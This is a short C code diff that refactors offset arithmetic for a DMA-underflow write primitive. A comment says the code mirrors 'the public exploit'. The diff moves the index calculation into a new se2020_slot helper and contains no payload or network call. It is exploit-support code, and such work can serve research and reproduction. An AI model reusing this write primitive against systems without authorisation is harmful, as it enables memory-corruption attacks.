@@ -20,19 +20,22 @@
 #endif
 
 /* This mirrors the unusual DMA-underflow write order in the public exploit. */
-static inline void se2020_set32(SE_U32 *buf, SE_U64 start, SE_U64 addr,
-                                SE_U32 val)
+static inline SE_U32 se2020_slot(SE_U64 start, SE_U64 addr)
 {
     SE_U32 off = (SE_U32)(start - addr);
     SE_U32 group = off / (4 * 3);
     SE_U32 left = off % (4 * 3);
-    SE_U32 ov_off;
 
     if (left)
         group += 1;
 
-    ov_off = group * 3 + (left ? (12 - left) / 4 : 0) - 3 - 1;
-    buf[ov_off] = val;
+    return group * 3 + (left ? (12 - left) / 4 : 0) - 3 - 1;
+}
+
+static inline void se2020_set32(SE_U32 *buf, SE_U64 start, SE_U64 addr,
+                                SE_U32 val)
+{
+    buf[se2020_slot(start, addr)] = val;
 }
 
 static inline void se2020_set64(SE_U32 *buf, SE_U64 start, SE_U64 addr,
